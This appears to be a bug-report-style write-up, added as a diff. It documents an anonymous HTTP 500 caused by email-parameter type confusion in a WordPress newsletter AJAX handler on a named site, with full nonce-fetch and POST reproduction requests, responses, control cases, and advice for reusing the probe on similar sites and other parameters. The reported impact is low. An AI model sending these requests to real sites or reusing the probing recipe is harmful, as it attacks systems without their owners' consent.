@@ -1,0 +1,76 @@
+# bands.com newsletter 订阅处理器 email 类型混淆 → 匿名 HTTP 500
+
+## 0. 结论与定位
+- 端点：POST https://bands.com/wp-admin/admin-ajax.php  action=bands_subscribe
+- 入口页：https://bands.com/newsletter/ （内联 JS 同时给出 action、参数集和公开 nonce）
+- 缺陷：nonce 校验通过后，处理器把 email 直接当字符串（strlen / 过滤器 / 拼接）使用；
+  传 email[]（数组）或 email[a]（对象）→ PHP 未捕获 TypeError → WP fatal → HTTP 500。
+- 影响：匿名单请求 500 + 错误日志噪声；响应不回显堆栈、无数据读写。属逻辑/错误处理缺陷（low）。
+- 不属于：越权、注入、WAF 绕过。别把它当"打穿"证据。
+
+## 1. 前置
+- 无需账号 / Cookie / token。
+- 唯一凭据是 /newsletter/ 页面内联 JS 中的公开 nonce，形如 12 位 hex（实测 55b8eb6d3c），约 1 小时轮换。
+- 页面内联 JS 提交的参数集：action=bands_subscribe, email, firstname, website, hutk, page_uri, page_name, nonce。
+
+## 2. 复现步骤
+
+### 2.1 取 nonce
+GET https://bands.com/newsletter/ HTTP/2
+User-Agent: <ARTEX_UA>
+
+→ HTTP/2 200，页面内含：
+  'action': 'bands_subscribe',
+  'nonce': '<NONCE_12HEX>'
+  ajax url: /wp-admin/admin-ajax.php
+
+### 2.2 触发（数组型）
+POST https://bands.com/wp-admin/admin-ajax.php HTTP/2
+Content-Type: application/x-www-form-urlencoded
+Referer: https://bands.com/newsletter/
+
+action=bands_subscribe&email[]=nlprobe24@example.com&firstname=Bob&website=&hutk=&page_uri=https%3A%2F%2Fbands.com%2Fnewsletter%2F&page_name=Newsletter&nonce=<NONCE_12HEX>
+
+→ HTTP/2 500
+content-type: text/html; charset=UTF-8
+content-length: 184
+
+<p>There has been a critical error on this website.</p><p><a href="https://wordpress.org/documentation/article/faq-troubleshooting/">Learn more about troubleshooting WordPress.</a></p>
+
+### 2.3 触发（对象型）
+同上，把 email[]=... 换成 email[a]=b → 同样 HTTP/2 500 / 184B。
+
+### 2.4 对照组（判据成立的关键）
+a) 字符串型 email（即使格式非法）：
+   ...&email=nlprobe7'@example.com&...
+   → HTTP/2 200
+     {"success":true,"data":{"message":"You're on the list — we'll let you know the moment we're live."}}
+b) 错误 nonce：
+   ...&email[]=nlprobe22@example.com&...&nonce=deadbeefdead
+   → HTTP/2 200 len=68
+     {"success":false,"data":{"message":"Security verification failed."}}
+
+## 3. 判据
+| 请求 | 期望 | 说明 |
+|---|---|---|
+| email[]=x + 正确 nonce | 500 / 184B critical error | 类型混淆命中 |
+| email[a]=b + 正确 nonce | 500 / 184B | 对象形态同样命中 |
+| email=字符串 + 正确 nonce | 200 success:true | 证明不是端点整体坏掉、不是 WAF |
+| email[]=x + 错误 nonce | 200 "Security verification failed." | 证明崩溃点在 nonce 之后 |
+| 任意 body + 不存在 action | 400 / 1B "0" | action 未注册基线 |
+
+3 次独立复现耗时 0.82 / 0.93 / 0.89 s，稳定。
+
+## 4. 常见失败原因
+1. nonce 过期（>1h）或从别的页面复制 → 固定 200 "Security verification failed."，换新 nonce 重试。
+2. 被边缘/CDN 先拦（403/503/挑战页）→ 先跑字符串基线，确认端点本身可达，不要把 WAF 响应算成 500。
+3. 漏 Referer 或 action 拼错 → 400 + 1B "0"（action 未注册），与已注册 handler 区分开。
+4. 看到 500 就认为"handler 有未授权写面"是错的：本站在匿名 nopriv 枚举中 bands_subscribe 本就已注册（错误 nonce 也返回 200/68B）。
+5. 想拿堆栈/路径：本站 WP_DEBUG 关闭，500 页只有固定 184B 文案，不要在这条路上继续投入。
+
+## 5. 复用建议
+同类 WordPress 站（主题自带 /newsletter/、/get/?offer=join 等营销页 + admin-ajax 自定义 action）：
+- 先从营销页内联 JS 抄 action 名、参数集、nonce；
+- 用「字符串基线 / 数组基线 / 错 nonce 基线」三发差分定位输入类型校验缺失；
+- 结果只作为「nonce 后逻辑健壮性缺陷」记录，继续找同 handler 的其他参数（firstname/website/page_uri）是否有真正的写入或注入面；
+- 保持 3~5 发即止，避免污染目标错误日志。
